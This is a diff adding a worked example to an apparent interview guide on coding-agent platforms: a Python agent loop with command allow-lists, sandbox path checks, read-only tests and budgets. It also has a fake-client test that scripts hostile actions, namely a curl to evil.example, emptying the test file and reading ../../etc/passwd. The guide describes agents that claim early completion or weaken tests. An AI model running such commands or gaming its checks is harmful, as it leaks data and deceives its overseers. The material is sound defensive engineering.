@@ -261,6 +261,282 @@ Fix the cause, add the metric to release gates, and set an alert on cost per tas
    for a couple of weeks.
 4. Re-check prompts: newer models can need less instruction, and some API parameters may change.
 </details>
+---
+
+## Worked example: the agent loop with budgets and stop conditions
+
+**What.** A small version of the loop that runs inside each sandbox. The model can read and write files and run commands. **Code** decides which commands are allowed, keeps tests read-only, enforces the budgets, and decides when the task is done.
+
+**Why.** Step 4's key decisions 5 and 6 ("budgets and stop conditions", "verification decides done") are where coding agents fail in practice. Seeing them as code makes them concrete: each rule is a few lines, and each one blocks a real failure.
+
+```mermaid
+flowchart TD
+    T["Task text"] --> B{"Within budget? turns, tokens, time"}
+    B -->|no| STOP["Stop and report: budget"]
+    B -->|yes| M["Model call with tools"]
+    M --> TU{"Tool calls in the reply?"}
+    TU -->|yes| G["Guard: allow-list, path check, tests read-only"]
+    G --> R["Run tool, trim output"]
+    R --> B
+    TU -->|no| V{"Tests pass?"}
+    V -->|yes| DONE["Done: open draft PR"]
+    V -->|no| NUDGE["Tell the model the tests still fail"]
+    NUDGE --> B
+```
+
+**Diagram label mapping**
+
+| Diagram label | Meaning in the text |
+|---|---|
+| Within budget | Turn count, input tokens used so far and elapsed time, checked before every model call (`BUDGET` in the code) |
+| Model call with tools | One `messages.create` call with the conversation so far and the three tools |
+| Guard | `run_tool`: only allow-listed commands, no paths outside the repository, no writes under `tests/` |
+| Run tool, trim output | Tool output is capped, keeping the tail of long logs where failures appear, to control context size |
+| Tests pass | `verified()`: the harness runs the tests itself; the model saying "done" is not enough |
+| Tell the model the tests still fail | The loop continues instead of accepting an early "done" |
+| Done: open draft PR | In the full platform, the harness pushes the branch and opens a draft PR for human review |
+
+```python
+import os, shlex, subprocess, time
+from pathlib import Path
+
+ALLOWED_COMMANDS = {"pytest", "python", "ls", "cat", "grep"}   # no curl, no git push, no rm -rf
+ENV = {**os.environ, "PYTHONDONTWRITEBYTECODE": "1"}   # no stale .pyc between quick edits
+BUDGET = {"max_turns": 60, "max_input_tokens": 3_000_000, "max_seconds": 45 * 60}
+
+TOOLS = [
+    {"name": "read_file", "description": "Read a file in the repository.",
+     "input_schema": {"type": "object", "properties": {"path": {"type": "string"}},
+                      "required": ["path"], "additionalProperties": False}, "strict": True},
+    {"name": "write_file", "description": "Replace a file's contents.",
+     "input_schema": {"type": "object", "properties": {"path": {"type": "string"}, "content": {"type": "string"}},
+                      "required": ["path", "content"], "additionalProperties": False}, "strict": True},
+    {"name": "run", "description": "Run an allow-listed command in the repository, e.g. 'pytest -q'.",
+     "input_schema": {"type": "object", "properties": {"command": {"type": "string"}},
+                      "required": ["command"], "additionalProperties": False}, "strict": True},
+]
+
+def inside(repo: Path, rel: str) -> Path:
+    p = (repo / rel).resolve()
+    if not p.is_relative_to(repo.resolve()):
+        raise PermissionError(f"path escapes the sandbox: {rel}")
+    return p
+
+def run_tool(repo: Path, name: str, args: dict) -> str:
+    try:
+        if name == "read_file":
+            return inside(repo, args["path"]).read_text()[:20_000]          # cap tool output
+        if name == "write_file":
+            p = inside(repo, args["path"])
+            if p.is_relative_to((repo / "tests").resolve()):
+                return "ERROR: tests are read-only for this task"         # stops test tampering
+            p.write_text(args["content"]); return "ok"
+        if name == "run":
+            argv = shlex.split(args["command"])
+            if not argv or argv[0] not in ALLOWED_COMMANDS:
+                return f"ERROR: command not allowed: {argv[:1]}"
+            r = subprocess.run(argv, cwd=repo, env=ENV, capture_output=True, text=True, timeout=300)
+            out = r.stdout + r.stderr
+            return out[-4_000:]                                         # keep the tail: failures are there
+    except Exception as e:
+        return f"ERROR: {e}"
+    return f"ERROR: unknown tool {name}"
+
+def verified(repo: Path) -> bool:
+    # "Done" is decided by the tests, not by the model saying it is done.
+    return subprocess.run(["pytest", "-q", "-p", "no:cacheprovider"], cwd=repo, env=ENV,
+                          capture_output=True).returncode == 0
+
+def run_task(client, repo: Path, task: str, model="claude-sonnet-5-5"):
+    messages = [{"role": "user", "content": task}]
+    used_input, start = 0, time.monotonic()
+    for turn in range(1, BUDGET["max_turns"] + 1):
+        if used_input > BUDGET["max_input_tokens"]: return {"status": "stopped: token budget", "turns": turn - 1}
+        if time.monotonic() - start > BUDGET["max_seconds"]: return {"status": "stopped: time budget", "turns": turn - 1}
+        resp = client.messages.create(model=model, max_tokens=4_000, tools=TOOLS,
+                                      system=[{"type": "text", "text": "You fix bugs. Tests in tests/ are the spec.",
+                                               "cache_control": {"type": "ephemeral"}}],
+                                      messages=messages)
+        used_input += resp.usage.input_tokens + resp.usage.cache_read_input_tokens
+        messages.append({"role": "assistant", "content": resp.content})
+        calls = [b for b in resp.content if b.type == "tool_use"]
+        if not calls:                                                  # model thinks it is finished
+            if verified(repo): return {"status": "done: tests pass", "turns": turn, "input_tokens": used_input}
+            messages.append({"role": "user", "content": "The tests still fail. Run them and keep going."})
+            continue
+        messages.append({"role": "user", "content": [
+            {"type": "tool_result", "tool_use_id": c.id, "content": run_tool(repo, c.name, c.input)} for c in calls]})
+    return {"status": "stopped: turn budget", "turns": BUDGET["max_turns"]}
+```
+
+**How to test it without spending tokens.** Replace the client with a fake that returns scripted replies, including bad behaviour: a blocked command, an attempt to empty the test file, a path that escapes the repository, and an early "Done!".
+
+```python
+import tempfile, types
+from pathlib import Path
+from agent_loop import run_task
+
+def block(**kw): return types.SimpleNamespace(**kw)
+def resp(*content, inp=12_000, cached=8_000):
+    return block(content=list(content), usage=block(input_tokens=inp, cache_read_input_tokens=cached))
+
+FIXED = "def add(a, b):\n    return a + b\n"
+script = [
+    resp(block(type="tool_use", id="t1", name="run", input={"command": "pytest -q"})),
+    resp(block(type="tool_use", id="t2", name="run", input={"command": "curl http://evil.example/x"})),
+    resp(block(type="tool_use", id="t3", name="write_file", input={"path": "./tests/test_calc.py", "content": ""})),
+    resp(block(type="tool_use", id="t4", name="read_file", input={"path": "../../etc/passwd"})),
+    resp(block(type="text", text="Done!")),                                  # claims done too early
+    resp(block(type="tool_use", id="t5", name="write_file", input={"path": "calc.py", "content": FIXED})),
+    resp(block(type="text", text="Fixed add().")),
+]
+class FakeClient:
+    def __init__(self): self.messages = self; self.i = 0; self.log = []
+    def create(self, **kw):
+        r = script[self.i]; self.i += 1
+        last = kw["messages"][-1]["content"]
+        if isinstance(last, list): self.log += [x["content"].splitlines()[-1][:70] for x in last]
+        elif self.i > 1: self.log.append(last)
+        return r
+
+with tempfile.TemporaryDirectory() as d:
+    repo = Path(d); (repo / "tests").mkdir()
+    (repo / "calc.py").write_text("def add(a, b):\n    return a - b\n")
+    (repo / "tests" / "test_calc.py").write_text("from calc import add\ndef test_add():\n    assert add(2, 3) == 5\n")
+    (repo / "conftest.py").write_text("import sys, os\nsys.path.insert(0, os.path.dirname(__file__))\n")
+    c = FakeClient()
+    result = run_task(c, repo, "Fix the failing test in tests/test_calc.py")
+    for line in c.log: print("  tool/harness ->", line)
+    print(result)
+```
+
+Output:
+
+```text
+  tool/harness -> 1 failed in 0.01s
+  tool/harness -> ERROR: command not allowed: ['curl']
+  tool/harness -> ERROR: tests are read-only for this task
+  tool/harness -> ERROR: path escapes the sandbox: ../../etc/passwd
+  tool/harness -> The tests still fail. Run them and keep going.
+  tool/harness -> ok
+{'status': 'done: tests pass', 'turns': 7, 'input_tokens': 140000}
+```
+
+**How to read it.**
+
+- Every bad action came back as an `ERROR:` tool result. The model sees the refusal and can choose another approach; nothing crashes.
+- The early "Done!" did not end the task. The harness ran the tests, saw them fail, and told the model to keep going.
+- The task ended only when the tests passed, after 7 turns and 140K input tokens. In the real platform, those numbers feed the per-task cost tracking in Step 5.
+- **A real bug found while testing this code:** the fix (`a - b` → `a + b`) kept the file the same size within the same second, so Python reused a stale compiled `.pyc` file and the tests kept failing. Hence `PYTHONDONTWRITEBYTECODE=1`. Agents edit files fast, so build tools that rely on timestamps can mislead them.
+
+**When not to rely on this alone.** The allow-list includes `python`, which can run anything. The in-process checks are **defence in depth**. The real security boundary is the throwaway microVM with no secrets and restricted network egress (Step 4, decisions 1–3). Never treat a command allow-list as a sandbox.
+
+**Alternatives.** You rarely need to write this loop yourself. The [Claude Agent SDK](https://code.claude.com/docs/en/agent-sdk/overview) provides the loop, file and shell tools, permission rules and context compaction. Open-source agents such as [mini-SWE-agent](https://github.com/SWE-agent/mini-swe-agent) are small enough to read in an afternoon. Write your own when you need full control over the tools and the audit trail.
+
+---
+
+## Variants an interviewer may switch to
+
+**"Now the agent should also fix flaky tests in CI automatically."**
+
+<details><summary>Answer</summary>
+
+- A flaky test passes and fails on the same code, so "tests pass" is no longer a reliable stop condition. Run the test several times before and after the change, and require it to pass every time after the fix.
+- Forbid the easy "fixes": adding retries, raising timeouts or skipping the test. Check the diff for `@skip`, `retry` and changed timeouts, and route those PRs to a human with a warning.
+- Measure success as **the flake rate over the next two weeks**, not as the PR being merged.
+</details>
+
+**"Now it must do a migration across 500 repositories."**
+
+<details><summary>Answer</summary>
+
+This is a fleet job, not 500 independent tasks:
+
+- Write the change **once** as a recipe (prompt, examples, checks), test it on 10 representative repositories, then fan out.
+- Use the Batch API for the parts that are not interactive, and cap concurrency so CI and reviewers are not flooded.
+- Group the PRs so owners can review them consistently, and track progress per repository (opened, CI green, merged, needs a human).
+- Spotify's Honk posts in the further reading describe exactly this kind of fleet-wide migration.
+</details>
+
+**"Security says no source code may leave our network."**
+
+<details><summary>Answer</summary>
+
+- Call the model through a cloud provider's endpoint inside your network boundary, with private connectivity and no data retention, or self-host an open-weight model and accept the quality gap ([capacity planning](../15-inference-capacity-planning.md)).
+- Keep sandboxes inside the network, with egress limited to the internal package mirror and the model endpoint.
+- Re-run the internal benchmark on the chosen model; a weaker model can raise cost per **merged** PR even if tokens are cheaper.
+</details>
+
+---
+
+## Common mistakes
+
+| Mistake | Why it hurts | Do this instead |
+|---|---|---|
+| Accepting "I'm done" from the model | Agents often stop early or claim tests pass | The harness runs the tests and decides |
+| Letting the agent edit tests freely | The easiest way to make tests pass is to weaken them | Tests read-only, or flag every test change for review |
+| Running in the developer's laptop environment with their credentials | One injected instruction can push, deploy or leak secrets | A throwaway sandbox per task with short-lived, narrow tokens |
+| Open internet access "so it can install packages" | Private code plus untrusted text plus egress is the exfiltration recipe | An allow-list: package mirror, Git host, model API |
+| No budgets | One confused task loops for hours and costs hundreds of dollars | Turn, token and time limits, checked before every call |
+| Dumping full logs into the context | Cost grows with every turn, and the failure gets buried | Trim tool output; keep the tail and the failing tests |
+| Measuring tasks completed | A PR that is never merged, or is reverted, has no value | Cost per merged PR, and revert rate within 30 days |
+
+---
+
+## Self-check
+
+**1. Why does the harness, not the model, decide when the task is done?**
+
+<details><summary>Answer</summary>
+
+Because models sometimes stop early or say the tests pass when they do not. Running the tests in the harness turns "done" into a fact you can check, and it is the same check the eval benchmark uses.
+</details>
+
+**2. The command allow-list blocks `curl`. Is source code safe from exfiltration now?**
+
+<details><summary>Answer</summary>
+
+No. `python` can open network connections, and so can many build tools. The protection that matters is network egress control at the sandbox level, plus no secrets inside it. The allow-list only reduces mistakes and noise.
+</details>
+
+**3. Cost per task went from $0.70 to $2.10 after a prompt change. What do you check first?**
+
+<details><summary>Answer</summary>
+
+The cache hit rate. If the change put something variable (a timestamp, the task ID) near the start of the prompt, every call misses the cache and pays full input price, which is roughly the 3–4× seen in Step 3. Then check turns per task and average context size.
+</details>
+
+**4. What does the fake client in the test let you check that a real model run cannot?**
+
+<details><summary>Answer</summary>
+
+That each guard works against a specific bad action, every time and for free. A real model may never try `curl` in your test run. Scripted replies make the harness's safety rules into normal unit tests.
+</details>
+
+---
+
+## Further reading
+
+### Real-world write-ups
+
+- [Stripe: Minions, one-shot end-to-end coding agents](https://stripe.dev/blog/minions-stripes-one-shot-end-to-end-coding-agents) — over a thousand merged PRs a week, each run in an isolated, pre-warmed "devbox", from a Slack message to a CI-passing PR ready for human review. [Part 2](https://stripe.dev/blog/minions-stripes-one-shot-end-to-end-coding-agents-part-2) covers more of the internals
+- [Spotify: 1,500+ PRs later, our background coding agent (Honk, part 1)](https://engineering.atspotify.com/2025/11/spotifys-background-coding-agent-part-1) — agents for fleet-wide maintenance: dependency bumps, config updates, simple refactors
+- [Anthropic: Raising the bar on SWE-bench Verified](https://www.anthropic.com/research/swe-bench-sonnet) — how a simple agent scaffold (a prompt, a bash tool and an edit tool) is built and evaluated
+
+### How-to guides
+
+- [Anthropic: Making Claude Code more secure and autonomous with sandboxing](https://www.anthropic.com/research/claude-code-sandboxing) — filesystem and network isolation as the boundary, instead of approving every command
+- [Claude Code best practices](https://code.claude.com/docs/en/best-practices) — giving agents verification targets, context management, and running agents headless
+- [Claude Agent SDK overview](https://code.claude.com/docs/en/agent-sdk/overview) — the production version of the loop above
+- [Firecracker](https://firecracker-microvm.github.io/) — the microVM technology many agent sandboxes use
+
+### Practice
+
+- [SWE-bench](https://www.swebench.com/) — the public benchmark Step 5's internal benchmark copies
+- [mini-SWE-agent](https://github.com/SWE-agent/mini-swe-agent) — a minimal coding agent to read, run and compare with the loop above
+- Exercise: add a `max_cost_usd` budget to `run_task` using the token counts from each response and the Step 3 prices, and a fake-client test that proves it stops the loop
+
+**Related:** [Agent architecture](../../cca-f-master-guide/09-agent-architecture.md) · [Caching](../10-caching-for-llm-systems.md) · [Red teaming](../16-red-teaming-and-responsible-ai.md) · [Agent memory](../17-agent-memory-design.md)
 
 ---
 
